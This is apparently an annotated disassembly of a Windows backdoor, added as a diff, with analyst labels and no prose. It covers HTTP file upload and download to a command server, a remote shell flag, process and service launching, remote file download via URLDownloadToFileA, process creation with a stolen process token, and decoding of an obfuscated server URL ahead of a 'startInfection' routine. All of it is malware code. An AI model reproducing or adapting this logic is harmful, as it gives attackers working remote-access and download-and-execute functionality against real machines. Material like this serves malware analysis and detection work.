+.text:00402364                 push    40000000h
+.text:00402369                 jmp     short attemptCreateFile
+.text:0040236B
+.text:0040236B
+.text:0040236B PrepGetf:
+.text:0040236B                 push    ebx
+.text:0040236C                 push    80h
+.text:00402371                 push    3
+.text:00402373                 push    ebx
+.text:00402374                 push    edi
+.text:00402375                 push    80000000h
+.text:0040237A
+.text:0040237A attemptCreateFile:
+.text:0040237A                 lea     eax, [ebp+FileName]
+.text:00402380                 push    eax
+.text:00402381                 call    ds:CreateFileA
+.text:00402387                 cmp     eax, 0FFFFFFFFh
+.text:0040238A                 mov     [ebp+hFile], eax
+.text:0040238D                 jz      cleanup
+.text:00402393                 cmp     [ebp+var_18], ebx
+.text:00402396                 jz      short checkFileSize
+.text:00402398                 push    String
+.text:0040239E                 call    ds:atoi
+.text:004023A4                 pop     ecx
+.text:004023A5                 mov     edi, eax
+.text:004023A7                 jmp     short prepConnection
+.text:004023A9
+.text:004023A9
+.text:004023A9 checkFileSize:
+.text:004023A9                 lea     eax, [ebp+FileSizeHigh]
+.text:004023AC                 push    eax
+.text:004023AD                 push    [ebp+hFile]
+.text:004023B0                 call    ds:GetFileSize
+.text:004023B6                 mov     edi, eax
+.text:004023B8                 cmp     edi, 0FFFFFFFFh
+.text:004023BB                 jz      cleanup
+.text:004023C1                 cmp     [ebp+FileSizeHigh], ebx
+.text:004023C4                 jnz     cleanup
+.text:004023CA                 push    edi
+.text:004023CB                 lea     eax, [ebp+Buffer]
+.text:004023D1                 push    offset aFilesizeD
+.text:004023D6                 push    eax
+.text:004023D7                 call    ds:sprintf
+.text:004023DD                 add     esp, 0Ch
+.text:004023E0
+.text:004023E0 prepConnection:
+.text:004023E0                 lea     eax, [ebp+Str]
+.text:004023E6                 push    eax
+.text:004023E7                 push    offset aS_1
+.text:004023EC                 push    Buffer
+.text:004023F2                 call    ds:sscanf
+.text:004023F8                 add     esp, 0Ch
+.text:004023FB                 lea     ecx, [ebp+var_4C]
+.text:004023FE                 push    dword_404794
+.text:00402404                 call    UpdateString
+.text:00402409                 lea     eax, [ebp+Str]
+.text:0040240F                 lea     ecx, [ebp+var_4C]
+.text:00402412                 push    eax
+.text:00402413                 call    EnsureTrailingSlash
+.text:00402418                 cmp     [ebp+var_18], ebx
+.text:0040241B                 jnz     short attemptEstablishConnection
+.text:0040241D                 lea     eax, [ebp+Buffer]
+.text:00402423                 lea     ecx, [ebp+var_4C]
+.text:00402426                 push    eax
+.text:00402427                 call    UpdateString3
+.text:0040242C
+.text:0040242C attemptEstablishConnection:
+.text:0040242C                 lea     ecx, [ebp+var_4C]
+.text:0040242F                 call    EstablishConnection
+.text:00402434                 test    eax, eax
+.text:00402436                 jz      cleanup
+.text:0040243C                 mov     [ebp+Destination], edi
+.text:0040243F
+.text:0040243F Connect:
+.text:0040243F                 lea     ecx, [ebp+var_4C]
+.text:00402442                 call    CloseConnection
+.text:00402447                 lea     ecx, [ebp+var_4C]
+.text:0040244A                 call    EstablishConnection
+.text:0040244F                 cmp     eax, ebx
+.text:00402451                 jz      failedConnection
+.text:00402457                 cmp     [ebp+var_18], ebx
+.text:0040245A                 mov     [ebp+NumberOfBytesRead], ebx
+.text:0040245D                 mov     edi, 20000h
+.text:00402462                 jnz     short HTTP
+.text:00402464                 cmp     [ebp+Destination], edi
+.text:00402467                 mov     eax, edi
+.text:00402469                 jg      short execGetf
+.text:0040246B                 mov     eax, [ebp+Destination]
+.text:0040246E
+.text:0040246E execGetf:
+.text:0040246E                 sub     [ebp+Destination], eax
+.text:00402471                 lea     ecx, [ebp+NumberOfBytesRead]
+.text:00402474                 push    ebx
+.text:00402475                 push    ecx
+.text:00402476                 push    eax
+.text:00402477                 push    esi
+.text:00402478                 push    [ebp+hFile]
+.text:0040247B                 call    ds:ReadFile
+.text:00402481
+.text:00402481 HTTP:
+.text:00402481                 push    [ebp+NumberOfBytesRead]
+.text:00402484                 lea     ecx, [ebp+var_4C]
+.text:00402487                 push    esi
+.text:00402488                 call    sendHttpHeaders
+.text:0040248D                 cmp     eax, ebx
+.text:0040248F                 mov     [ebp+var_20], eax
+.text:00402492                 jz      finishStartAddress
+.text:00402498                 cmp     [ebp+var_18], ebx
+.text:0040249B                 jz      finishStartAddress
+.text:004024A1                 cmp     [ebp+Destination], edi
+.text:004024A4                 jg      short execPutf
+.text:004024A6                 mov     edi, [ebp+Destination]
+.text:004024A9
+.text:004024A9 execPutf:
+.text:004024A9
+.text:004024A9                 lea     eax, [ebp+NumberOfBytesRead]
+.text:004024AC                 lea     ecx, [ebp+var_4C]
+.text:004024AF                 push    eax
+.text:004024B0                 push    edi
+.text:004024B1                 push    esi
+.text:004024B2                 call    ReadInternetFileData
+.text:004024B7                 push    offset SubStr
+.text:004024BC                 push    esi
+.text:004024BD                 mov     [ebp+var_20], eax
+.text:004024C0                 call    ds:strstr
+.text:004024C6                 pop     ecx
+.text:004024C7                 cmp     eax, ebx
+.text:004024C9                 pop     ecx
+.text:004024CA                 jnz     cleanup
+.text:004024D0                 xor     eax, eax
+.text:004024D2                 cmp     [ebp+NumberOfBytesRead], 3
+.text:004024D6                 jbe     short preformWriteFile
+.text:004024D8
+.text:004024D8 checkForNewlineAndReturn:
+.text:004024D8                 cmp     byte ptr [esi+eax], 0Dh
+.text:004024DC                 jnz     short prepToWriteWord
+.text:004024DE                 cmp     byte ptr [eax+esi+1], 0Ah
+.text:004024E3                 jnz     short prepToWriteWord
+.text:004024E5                 cmp     byte ptr [eax+esi+2], 0Dh
+.text:004024EA                 jnz     short prepToWriteWord
+.text:004024EC                 cmp     byte ptr [eax+esi+3], 0Ah
+.text:004024F1                 jz      short checkIfEndOfWrite
+.text:004024F3
+.text:004024F3 prepToWriteWord:
+.text:004024F3
+.text:004024F3                 inc     eax
+.text:004024F4                 lea     ecx, [eax+3]
+.text:004024F7                 cmp     ecx, [ebp+NumberOfBytesRead]
+.text:004024FA                 jb      short checkForNewlineAndReturn
+.text:004024FC                 jmp     short preformWriteFile
+.text:004024FE
+.text:004024FE
+.text:004024FE checkIfEndOfWrite:
+.text:004024FE                 lea     ecx, [eax+4]
+.text:00402501                 cmp     ecx, [ebp+NumberOfBytesRead]
+.text:00402504                 jnz     short moveToNextByte
+.text:00402506                 mov     [ebp+NumberOfBytesRead], ebx
+.text:00402509                 jmp     short preformWriteFile
+.text:0040250B
+.text:0040250B
+.text:0040250B moveToNextByte:
+.text:0040250B                 mov     ecx, [ebp+NumberOfBytesRead]
+.text:0040250E                 push    0FFFFFFFCh
+.text:00402510                 mov     [ecx+esi], bl
+.text:00402513                 pop     ecx
+.text:00402514                 sub     ecx, eax
+.text:00402516                 lea     eax, [eax+esi+4]
+.text:0040251A                 add     [ebp+NumberOfBytesRead], ecx
+.text:0040251D                 mov     [ebp+lpBuffer], eax
+.text:00402520
+.text:00402520 preformWriteFile:
+.text:00402520
+.text:00402520                 cmp     [ebp+var_20], ebx
+.text:00402523                 jz      short checkIfWriteFinished
+.text:00402525                 mov     edi, [ebp+NumberOfBytesRead]
+.text:00402528                 lea     eax, [ebp+NumberOfBytesRead]
+.text:0040252B                 push    ebx
+.text:0040252C                 push    eax
+.text:0040252D                 push    edi
+.text:0040252E                 push    [ebp+lpBuffer]
+.text:00402531                 push    [ebp+hFile]
+.text:00402534                 call    ds:WriteFile
+.text:0040253A
+.text:0040253A checkIfWriteFinished:
+.text:0040253A                 sub     [ebp+Destination], edi
+.text:0040253D                 cmp     [ebp+NumberOfBytesRead], ebx
+.text:00402540                 mov     [ebp+lpBuffer], esi
+.text:00402543                 jz      short finishStartAddress
+.text:00402545                 cmp     [ebp+var_20], ebx
+.text:00402548                 jnz     execPutf
+.text:0040254E
+.text:0040254E finishStartAddress:
+.text:0040254E
+.text:0040254E                 cmp     [ebp+Destination], ebx
+.text:00402551                 jle     short cleanup
+.text:00402553                 cmp     [ebp+var_20], ebx
+.text:00402556                 jz      short cleanup
+.text:00402558                 jmp     Connect
+.text:0040255D
+.text:0040255D
+.text:0040255D failedConnection:
+.text:0040255D                 lea     ecx, [ebp+var_4C]
+.text:00402560                 call    CloseConnection
+.text:00402565
+.text:00402565 cleanup:
+.text:00402565
+.text:00402565                 cmp     [ebp+lpBuffer], ebx
+.text:00402568                 jz      short failedOpNew
+.text:0040256A                 push    esi
+.text:0040256B                 call    ??3@YAXPAX@Z
+.text:00402570                 pop     ecx
+.text:00402571
+.text:00402571 failedOpNew:
+.text:00402571
+.text:00402571                 cmp     [ebp+hFile], 0FFFFFFFFh
+.text:00402575                 jz      short returnError
+.text:00402577                 push    [ebp+hFile]
+.text:0040257A                 call    ds:CloseHandle
+.text:00402580
+.text:00402580 returnError:
+.text:00402580                 push    1
+.text:00402582                 pop     esi
+.text:00402582
+.text:00402583
+.text:00402583 exitStartAddress:
+.text:00402583                 or      [ebp+var_4], 0FFFFFFFFh
+.text:00402587                 lea     ecx, [ebp+var_4C]
+.text:0040258A                 call    MakeClean
+.text:0040258F                 mov     ecx, [ebp+var_C]
+.text:00402592                 mov     eax, esi
+.text:00402594                 pop     edi
+.text:00402595                 pop     esi
+.text:00402596                 pop     ebx
+.text:00402597                 mov     large fs:0, ecx
+.text:0040259E                 leave
+.text:0040259F                 retn    4
+.text:0040259F
+.text:0040259F StartAddress    endp
+.text:0040259F
+.text:004025A2
+.text:004025A2
+.text:004025A2
+.text:004025A2
+.text:004025A2
+.text:004025A2
+.text:004025A2 ConfirmQuit     proc near
+.text:004025A2
+.text:004025A2 Destination     = dword ptr  8
+.text:004025A2 arg_4           = dword ptr  0Ch
+.text:004025A2 hFile           = dword ptr  10h
+.text:004025A2
+.text:004025A2                 push    ebp
+.text:004025A3                 mov     ebp, esp
+.text:004025A5                 push    ebx
+.text:004025A6                 xor     ebx, ebx
+.text:004025A8                 cmp     shellRunning, ebx
+.text:004025AE                 push    esi
+.text:004025AF                 mov     esi, [ebp+Destination]
+.text:004025B2                 push    edi
+.text:004025B3                 jz      short closeConnection
+.text:004025B5                 push    offset aShellStartedWa
+.text:004025BA                 push    esi
+.text:004025BB                 call    strcat
+.text:004025C0                 push    [ebp+hFile]
+.text:004025C3                 push    offset aExit
+.text:004025C8                 call    writeToFile
+.text:004025CD                 add     esp, 10h
+.text:004025D0                 push    0FFFFFFFFh
+.text:004025D2                 push    hObject
+.text:004025D8                 call    ds:WaitForSingleObject
+.text:004025DE                 push    offset aOk_0
+.text:004025E3                 push    esi
+.text:004025E4                 mov     shellRunning, ebx
+.text:004025EA                 call    strcat
+.text:004025EF                 pop     ecx
+.text:004025F0                 pop     ecx
+.text:004025F1
+.text:004025F1 closeConnection:
+.text:004025F1                 push    offset aSoLong
+.text:004025F6                 push    esi
+.text:004025F7                 call    strcat
+.text:004025FC                 push    esi
+.text:004025FD                 call    strlen
+.text:00402602                 mov     edi, [ebp+arg_4]
+.text:00402605                 add     esp, 0Ch
+.text:00402608                 mov     ecx, edi
+.text:0040260A                 mov     [ebp+Destination], eax
+.text:0040260D                 call    CloseConnection
+.text:00402612
+.text:00402612 openConnection:
+.text:00402612                 mov     ecx, edi
+.text:00402614                 call    EstablishConnection
+.text:00402619                 test    eax, eax
+.text:0040261B                 jnz     short finish_confirmQuit
+.text:0040261D                 mov     ecx, edi
+.text:0040261F                 call    CloseConnection
+.text:00402624                 push    0EA60h
+.text:00402629                 inc     ebx
+.text:0040262A                 call    ds:Sleep
+.text:00402630                 cmp     ebx, 5
+.text:00402633                 jb      short openConnection
+.text:00402635
+.text:00402635 finish_confirmQuit:
+.text:00402635                 push    [ebp+Destination]
+.text:00402638                 mov     ecx, edi
+.text:0040263A                 push    esi
+.text:0040263B                 call    sendHttpHeaders
+.text:00402640                 pop     edi
+.text:00402641                 pop     esi
+.text:00402642                 pop     ebx
+.text:00402643                 pop     ebp
+.text:00402644                 retn
+.text:00402644 ConfirmQuit     endp
+.text:00402644
+.text:00402645
+.text:00402645
+.text:00402645
+.text:00402645
+.text:00402645
+.text:00402645
+.text:00402645 runStart        proc near
+.text:00402645
+.text:00402645 StartupInfo     = _STARTUPINFOA ptr -54h
+.text:00402645 ProcessInformation= _PROCESS_INFORMATION ptr -10h
+.text:00402645 Destination     = dword ptr  8
+.text:00402645
+.text:00402645                 push    ebp
+.text:00402646                 mov     ebp, esp
+.text:00402648                 sub     esp, 54h
+.text:0040264B                 push    ebx
+.text:0040264C                 push    esi
+.text:0040264D                 xor     esi, esi
+.text:0040264F                 push    edi
+.text:00402650                 cmp     lpServiceName, esi
+.text:00402656                 jnz     short checkIfP
+.text:00402658                 push    offset aSyntaxErrorUsa_1
+.text:0040265D                 jmp     exitWithError
+.text:00402662
+.text:00402662
+.text:00402662 checkIfP:
+.text:00402662                 push    Str
+.text:00402668                 mov     edi, ds:_strcmpi
+.text:0040266E                 push    offset aP
+.text:00402673                 call    edi
+.text:00402675                 pop     ecx
+.text:00402676                 test    eax, eax
+.text:00402678                 pop     ecx
+.text:00402679                 jnz     short checkIfS
+.text:0040267B                 push    44h
+.text:0040267D                 lea     eax, [ebp+StartupInfo]
+.text:00402680                 pop     edi
+.text:00402681                 push    edi
+.text:00402682                 push    esi
+.text:00402683                 push    eax
+.text:00402684                 call    memset
+.text:00402689                 add     esp, 0Ch
+.text:0040268C                 lea     ecx, [ebp+ProcessInformation]
+.text:0040268F                 mov     [ebp+StartupInfo.cb], edi
+.text:00402692                 mov     [ebp+StartupInfo.wShowWindow], si
+.text:00402696                 push    1
+.text:00402698                 pop     eax
+.text:00402699                 push    ecx
+.text:0040269A                 lea     ecx, [ebp+StartupInfo]
+.text:0040269D                 push    ecx
+.text:0040269E                 push    esi
+.text:0040269F                 push    esi
+.text:004026A0                 push    esi
+.text:004026A1                 push    eax
+.text:004026A2                 push    esi
+.text:004026A3                 push    esi
+.text:004026A4                 mov     [ebp+StartupInfo.dwFlags], eax
+.text:004026A7                 push    lpServiceName
+.text:004026AD                 push    esi
+.text:004026AE                 call    ds:CreateProcessA
+.text:004026B4                 test    eax, eax
+.text:004026B6                 jz      short failedCreateProcess
+.text:004026B8                 push    offset aProgramStarted
+.text:004026BD                 jmp     short validProcessHandle
+.text:004026BF
+.text:004026BF
+.text:004026BF failedCreateProcess:
+.text:004026BF                 push    offset aCreateprocessF
+.text:004026C4
+.text:004026C4 validProcessHandle:
+.text:004026C4                 push    [ebp+Destination]
+.text:004026C7                 call    strcat
+.text:004026CC                 mov     esi, ds:CloseHandle
+.text:004026D2                 pop     ecx
+.text:004026D3                 pop     ecx
+.text:004026D4                 push    [ebp+ProcessInformation.hProcess]
+.text:004026D7                 call    esi
+.text:004026D9                 push    [ebp+ProcessInformation.hThread]
+.text:004026DC                 jmp     closeFinalHandle
+.text:004026E1
+.text:004026E1
+.text:004026E1 checkIfS:
+.text:004026E1                 push    Str
+.text:004026E7                 push    offset aS
+.text:004026EC                 call    edi
+.text:004026EE                 pop     ecx
+.text:004026EF                 test    eax, eax
+.text:004026F1                 pop     ecx
+.text:004026F2                 jnz     exitRunStart
+.text:004026F8                 push    4
+.text:004026FA                 push    esi
+.text:004026FB                 push    esi
+.text:004026FC                 call    ds:OpenSCManagerA
+.text:00402702                 mov     ebx, eax
+.text:00402704                 cmp     ebx, esi
+.text:00402706                 jnz     short validSCManagerHandle
+.text:00402708                 push    offset aOpenscmanagerF
+.text:0040270D
+.text:0040270D exitWithError:
+.text:0040270D                 push    [ebp+Destination]
+.text:00402710                 call    strcat
+.text:00402715                 pop     ecx
+.text:00402716                 pop     ecx
+.text:00402717                 jmp     exitRunStart
+.text:0040271C
+.text:0040271C
+.text:0040271C validSCManagerHandle:
+.text:0040271C                 push    0F003Fh
+.text:00402721                 push    lpServiceName
+.text:00402727                 push    ebx
+.text:00402728                 call    ds:OpenServiceA
+.text:0040272E                 mov     edi, eax
+.text:00402730                 cmp     edi, esi
+.text:00402732                 jnz     short validServiceHandle
+.text:00402734                 call    ds:GetLastError
+.text:0040273A                 cmp     eax, 424h
+.text:0040273F                 jnz     short failedOpenService
+.text:00402741                 push    offset aServiceDoesNot
+.text:00402746                 jmp     short exitWithErrorAndCloseHandle
+.text:00402748
+.text:00402748
+.text:00402748 failedOpenService:
+.text:00402748                 push    offset aStartserviceFa
+.text:0040274D
+.text:0040274D exitWithErrorAndCloseHandle:
+.text:0040274D                 push    [ebp+Destination]
+.text:00402750                 call    strcat
+.text:00402755                 pop     ecx
+.text:00402756                 pop     ecx
+.text:00402757                 push    ebx
+.text:00402758                 call    ds:CloseServiceHandle
+.text:0040275E                 jmp     short exitRunStart
+.text:00402760
+.text:00402760
+.text:00402760 validServiceHandle:
+.text:00402760                 push    esi
+.text:00402761                 push    esi
+.text:00402762                 push    edi
+.text:00402763                 call    ds:StartServiceA
+.text:00402769                 test    eax, eax
+.text:0040276B                 jz      short failedStartService
+.text:0040276D                 push    offset aServiceStarted
+.text:00402772                 jmp     short finishStartService
+.text:00402774
+.text:00402774
+.text:00402774 failedStartService:
+.text:00402774                 call    ds:GetLastError
+.text:0040277A                 cmp     eax, 420h
+.text:0040277F                 jnz     short ErrorForStartService
+.text:00402781                 push    offset aServiceIsRunni
+.text:00402786                 jmp     short finishStartService
+.text:00402788
+.text:00402788
+.text:00402788 ErrorForStartService:
+.text:00402788                 push    offset aStartserviceFa
+.text:0040278D
+.text:0040278D finishStartService:
+.text:0040278D
+.text:0040278D                 push    [ebp+Destination]
+.text:00402790                 call    strcat
+.text:00402795                 mov     esi, ds:CloseServiceHandle
+.text:0040279B                 pop     ecx
+.text:0040279C                 pop     ecx
+.text:0040279D                 push    edi
+.text:0040279E                 call    esi
+.text:004027A0                 push    ebx
+.text:004027A1
+.text:004027A1 closeFinalHandle:
+.text:004027A1                 call    esi
+.text:004027A3
+.text:004027A3 exitRunStart:
+.text:004027A3
+.text:004027A3                 pop     edi
+.text:004027A4                 pop     esi
+.text:004027A5                 pop     ebx
+.text:004027A6                 leave
+.text:004027A7                 retn
+.text:004027A7 runStart        endp
+.text:004027A7
+.text:004027A8
+.text:004027A8
+.text:004027A8
+.text:004027A8
+.text:004027A8
+.text:004027A8 Pidrun          proc near
+.text:004027A8
+.text:004027A8 Destination     = dword ptr  4
+.text:004027A8
+.text:004027A8                 cmp     lpServiceName, 0
+.text:004027AF                 jz      short PidrunError
+.text:004027B1                 mov     eax, Str
+.text:004027B6                 test    eax, eax
+.text:004027B8                 jz      short PidrunError
+.text:004027BA                 push    eax
+.text:004027BB                 call    ds:atol
+.text:004027C1                 push    eax
+.text:004027C2                 push    lpServiceName
+.text:004027C8                 push    [esp+0Ch+Destination]
+.text:004027CC                 call    CreateProcess
+.text:004027D1                 add     esp, 10h
+.text:004027D4                 retn
+.text:004027D5
+.text:004027D5
+.text:004027D5 PidrunError:
+.text:004027D5
+.text:004027D5                 push    offset aSyntaxError
+.text:004027DA                 push    [esp+4+Destination]
+.text:004027DE                 call    strcat
+.text:004027E3                 pop     ecx
+.text:004027E4                 pop     ecx
+.text:004027E5                 retn
+.text:004027E5 Pidrun          endp
+.text:004027E5
+.text:004027E6
+.text:004027E6
+.text:004027E6
+.text:004027E6
+.text:004027E6
+.text:004027E6 GetURL          proc near
+.text:004027E6
+.text:004027E6 Destination     = dword ptr  4
+.text:004027E6
+.text:004027E6                 mov     ecx, Str
+.text:004027EC                 xor     edx, edx
+.text:004027EE                 cmp     ecx, edx
+.text:004027F0                 jz      short getURLError
+.text:004027F2                 mov     eax, lpServiceName
+.text:004027F7                 cmp     eax, edx
+.text:004027F9                 jz      short getURLError
+.text:004027FB                 push    edx
+.text:004027FC                 push    edx
+.text:004027FD                 push    eax
+.text:004027FE                 push    ecx
+.text:004027FF                 push    edx
+.text:00402800                 call    URLDownloadToFileA
+.text:00402805                 retn
+.text:00402806
+.text:00402806
+.text:00402806 getURLError:
+.text:00402806
+.text:00402806                 push    offset aSyntaxErrorUsa_2
+.text:0040280B                 push    [esp+4+Destination]
+.text:0040280F                 call    strcat
+.text:00402814                 pop     ecx
+.text:00402815                 pop     ecx
+.text:00402816                 retn
+.text:00402816 GetURL          endp
+.text:00402816
+.text:00402817
+.text:00402817
+.text:00402817
+.text:00402817
+.text:00402817
+.text:00402817
+.text:00402817 CreateProcess   proc near
+.text:00402817
+.text:00402817 CommandLine     = byte ptr -260h
+.text:00402817 Buffer          = byte ptr -15Ch
+.text:00402817 StartupInfo     = _STARTUPINFOA ptr -5Ch
+.text:00402817 ProcessInformation= _PROCESS_INFORMATION ptr -18h
+.text:00402817 var_8           = dword ptr -8
+.text:00402817 TokenHandle     = dword ptr -4
+.text:00402817 Destination     = dword ptr  8
+.text:00402817 arg_4           = dword ptr  0Ch
+.text:00402817 dwProcessId     = dword ptr  10h
+.text:00402817
+.text:00402817                 push    ebp
+.text:00402818                 mov     ebp, esp
+.text:0040281A                 sub     esp, 260h
+.text:00402820                 push    edi
+.text:00402821                 xor     edi, edi
+.text:00402823                 cmp     [ebp+dwProcessId], edi
+.text:00402826                 mov     [ebp+var_8], edi
+.text:00402829                 jnz     short validProcessID
+.text:0040282B                 call    ds:GetCurrentProcess
+.text:00402831                 jmp     short checkHandle
+.text:00402833
+.text:00402833
+.text:00402833 validProcessID:
+.text:00402833                 push    [ebp+dwProcessId]
+.text:00402836                 push    edi
+.text:00402837                 push    1F0FFFh
+.text:00402837
+.text:00402837
+.text:0040283C                 call    ds:OpenProcess
+.text:00402842
+.text:00402842 checkHandle:
+.text:00402842                 cmp     eax, 0FFFFFFFFh
+.text:00402845                 mov     [ebp+dwProcessId], eax
+.text:00402848                 jnz     short validHandle
+.text:0040284A                 call    ds:GetLastError
+.text:00402850                 push    eax
+.text:00402851                 lea     eax, [ebp+Buffer]
+.text:00402857                 push    offset aFailedWithD
+.text:0040285C                 push    eax
+.text:0040285D                 call    ds:sprintf
+.text:00402863                 lea     eax, [ebp+Buffer]
+.text:00402869                 push    eax
+.text:0040286A                 push    [ebp+Destination]
+.text:0040286D                 call    strcat
+.text:00402872                 add     esp, 14h
+.text:00402875                 xor     eax, eax
+.text:00402877                 jmp     exitCreateProcess
+.text:0040287C
+.text:0040287C
+.text:0040287C validHandle:
+.text:0040287C                 lea     eax, [ebp+TokenHandle]
+.text:0040287F                 push    esi
+.text:00402880                 push    eax
+.text:00402881                 push    0Bh
+.text:00402881
+.text:00402881
+.text:00402881
+.text:00402883                 push    [ebp+dwProcessId]
+.text:00402886                 call    ds:OpenProcessToken
+.text:0040288C                 mov     esi, ds:CloseHandle
+.text:00402892                 test    eax, eax
+.text:00402894                 jz      failedOpenProcessToken
+.text:0040289A                 push    ebx
+.text:0040289B                 push    44h
+.text:0040289D                 pop     ebx
+.text:0040289E                 lea     eax, [ebp+StartupInfo]
+.text:004028A1                 push    ebx
+.text:004028A2                 push    edi
+.text:004028A3                 push    eax
+.text:004028A4                 call    memset
+.text:004028A9                 push    [ebp+arg_4]
+.text:004028AC                 lea     eax, [ebp+CommandLine]
+.text:004028B2                 mov     [ebp+StartupInfo.cb], ebx
+.text:004028B5                 mov     ebx, ds:sprintf
+.text:004028BB                 push    offset aS_0
+.text:004028C0                 push    eax
+.text:004028C1                 mov     [ebp+StartupInfo.dwFlags], 1
+.text:004028C8                 mov     [ebp+StartupInfo.wShowWindow], di
+.text:004028CC                 call    ebx
+.text:004028CE                 add     esp, 18h
+.text:004028D1                 lea     eax, [ebp+ProcessInformation]
+.text:004028D4                 push    eax
+.text:004028D5                 lea     eax, [ebp+StartupInfo]
+.text:004028D8                 push    eax
+.text:004028D9                 push    edi
+.text:004028DA                 push    edi
+.text:004028DB                 push    edi
+.text:004028DC                 push    1
+.text:004028DE                 push    edi
+.text:004028DF                 lea     eax, [ebp+CommandLine]
+.text:004028E5                 push    edi
+.text:004028E6                 push    eax
+.text:004028E7                 push    edi
+.text:004028E8                 push    [ebp+TokenHandle]
+.text:004028EB                 call    ds:CreateProcessAsUserA
+.text:004028F1                 test    eax, eax
+.text:004028F3                 jz      short failedCreateProcessAsUser
+.text:004028F5                 push    offset aOk_1
+.text:004028FA                 push    [ebp+Destination]
+.text:004028FD                 call    strcat
+.text:00402902                 pop     ecx
+.text:00402903                 pop     ecx
+.text:00402904                 push    [ebp+ProcessInformation.hProcess]
+.text:00402907                 call    esi
+.text:00402909                 push    [ebp+ProcessInformation.hThread]
+.text:0040290C                 call    esi
+.text:0040290E                 mov     [ebp+var_8], 1
+.text:00402915                 jmp     short successfulProcessCreation
+.text:00402917
+.text:00402917
+.text:00402917 failedCreateProcessAsUser:
+.text:00402917                 call    ds:GetLastError
+.text:0040291D                 push    eax
+.text:0040291E                 lea     eax, [ebp+Buffer]
+.text:00402924                 push    offset aCreateFailedWi
+.text:00402929                 push    eax
+.text:0040292A                 call    ebx
+.text:0040292C                 lea     eax, [ebp+Buffer]
+.text:00402932                 push    eax
+.text:00402933                 push    [ebp+Destination]
+.text:00402936                 call    strcat
+.text:0040293B                 add     esp, 14h
+.text:0040293E
+.text:0040293E successfulProcessCreation:
+.text:0040293E                 push    [ebp+TokenHandle]
+.text:00402941                 call    esi
+.text:00402943                 pop     ebx
+.text:00402944                 jmp     short finishCreateProcess
+.text:00402946
+.text:00402946
+.text:00402946 failedOpenProcessToken:
+.text:00402946                 call    ds:GetLastError
+.text:0040294C                 push    eax
+.text:0040294D                 lea     eax, [ebp+Buffer]
+.text:00402953                 push    offset aFailedWithD
+.text:00402958                 push    eax
+.text:00402959                 call    ds:sprintf
+.text:0040295F                 lea     eax, [ebp+Buffer]
+.text:00402965                 push    eax
+.text:00402966                 push    [ebp+Destination]
+.text:00402969                 call    strcat
+.text:0040296E                 add     esp, 14h
+.text:00402971
+.text:00402971 finishCreateProcess:
+.text:00402971                 push    [ebp+dwProcessId]
+.text:00402974                 call    esi
+.text:00402976                 mov     eax, [ebp+var_8]
+.text:00402979                 pop     esi
+.text:0040297A
+.text:0040297A exitCreateProcess:
+.text:0040297A                 pop     edi
+.text:0040297B                 leave
+.text:0040297C                 retn
+.text:0040297C CreateProcess   endp
+.text:0040297C
+.text:0040297D
+.text:0040297D
+.text:0040297D
+.text:0040297D
+.text:0040297D
+.text:0040297D
+.text:0040297D
+.text:0040297D _WinMain@16     proc near
+.text:0040297D
+.text:0040297D Destination     = byte ptr -28h
+.text:0040297D Buffer          = byte ptr -27h
+.text:0040297D nSize           = dword ptr -4
+.text:0040297D hInstance       = dword ptr  8
+.text:0040297D hPrevInstance   = dword ptr  0Ch
+.text:0040297D lpCmdLine       = dword ptr  10h
+.text:0040297D nShowCmd        = dword ptr  14h
+.text:0040297D
+.text:0040297D                 push    ebp
+.text:0040297E                 mov     ebp, esp
+.text:00402980                 sub     esp, 28h
+.text:00402983                 push    ebx
+.text:00402984                 push    esi
+.text:00402985                 mov     esi, offset encoded_URL
+.text:0040298A                 push    edi
+.text:0040298B                 push    esi
+.text:0040298C                 call    strlen
+.text:00402991                 mov     [ebp+nSize], eax
+.text:00402994                 inc     eax
+.text:00402995                 push    eax
+.text:00402996                 call    ??2@YAPAXI@Z
+.text:0040299B                 mov     edi, eax
+.text:0040299D                 xor     ebx, ebx
+.text:0040299F                 pop     ecx
+.text:004029A0                 cmp     edi, ebx
+.text:004029A2                 pop     ecx
+.text:004029A3                 jnz     short InitializeMemory
+.text:004029A5                 push    1
+.text:004029A7                 pop     eax
+.text:004029A8                 jmp     Cleanup
+.text:004029AD
+.text:004029AD
+.text:004029AD InitializeMemory:
+.text:004029AD                 mov     eax, [ebp+nSize]
+.text:004029B0                 inc     eax
+.text:004029B1                 push    eax
+.text:004029B2                 push    ebx
+.text:004029B3                 push    edi
+.text:004029B4                 call    memset
+.text:004029B9                 add     esp, 0Ch
+.text:004029BC                 xor     ecx, ecx
+.text:004029BE                 cmp     [ebp+nSize], ebx
+.text:004029C1                 jbe     short GetName
+.text:004029C3                 mov     eax, edi
+.text:004029C5                 sub     esi, edi
+.text:004029C7
+.text:004029C7 NormalizeValues:
+.text:004029C7                 mov     dl, [esi+eax]
+.text:004029CA                 sar     dl, 1
+.text:004029CC                 and     dl, 7Fh
+.text:004029CF                 inc     ecx
+.text:004029D0                 mov     [eax], dl
+.text:004029D2                 inc     eax
+.text:004029D3                 cmp     ecx, [ebp+nSize]
+.text:004029D6                 jb      short NormalizeValues
+.text:004029D6
+.text:004029D6
+.text:004029D6
+.text:004029D8
+.text:004029D8 GetName:
+.text:004029D8                 lea     eax, [ebp+nSize]
+.text:004029DB                 mov     [ebp+nSize], 23h
+.text:004029E2                 push    eax
+.text:004029E2
+.text:004029E3                 lea     eax, [ebp+Buffer]
+.text:004029E6                 push    eax
+.text:004029E6
+.text:004029E7                 mov     [ebp+Destination], 2Fh
+.text:004029EB                 call    ds:GetComputerNameA
+.text:004029EB
+.text:004029EB
+.text:004029EB
+.text:004029F1                 test    eax, eax
+.text:004029F3                 jnz     short AppendSlash
+.text:004029F5                 mov     [ebp+Destination], bl
+.text:004029F8
+.text:004029F8 AppendSlash:
+.text:004029F8                 lea     eax, [ebp+Destination]
+.text:004029FB                 push    offset asc_4046C4
+.text:004029FB
+.text:00402A00                 push    eax
+.text:00402A00
+.text:00402A01                 call    strcat
+.text:00402A01
+.text:00402A06                 pop     ecx
+.text:00402A06
+.text:00402A07                 pop     ecx
+.text:00402A07
+.text:00402A08
+.text:00402A08 ProcessOrSleep:
+.text:00402A08                 cmp     dword_4047A4, ebx
+.text:00402A0E                 jnz     short EAXzero
+.text:00402A0E
+.text:00402A10                 lea     eax, [ebp+Destination]
+.text:00402A13                 push    1
+.text:00402A15                 push    eax
+.text:00402A16                 push    offset aMozilla40
+.text:00402A1B                 push    edi
+.text:00402A1C                 call    startInfection
+.text:00402A21                 add     esp, 10h
+.text:00402A21
+.text:00402A24                 cmp     dword_4047A4, ebx
+.text:00402A2A                 jnz     short EAXzero
